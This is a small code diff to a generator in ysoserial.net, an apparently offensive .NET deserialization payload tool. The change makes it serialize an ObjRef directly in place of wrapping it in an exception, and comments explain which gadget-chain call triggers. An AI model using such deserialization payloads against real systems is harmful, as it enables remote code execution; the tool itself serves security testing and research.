@@ -65,9 +65,10 @@ namespace ysoserial.Generators
             // MarshalByRefObject.CanCastToXmlType(string, string) gets initiated
             // when attempting to convert the ObjRef to String when retrieving the ClassName
             // from SerializationInfo in Exception.ctor(SerializationInfo, StreamingContext)
-            var exception = new ObjRefWrappingException(objRef);
+            //var exception = new ObjRefWrappingException(objRef);
 
-            return Serialize(exception, formatter, inputArgs);
+            //return Serialize(exception, formatter, inputArgs);
+            return Serialize(objRef, formatter, inputArgs);
         }
 
         public override string Name()
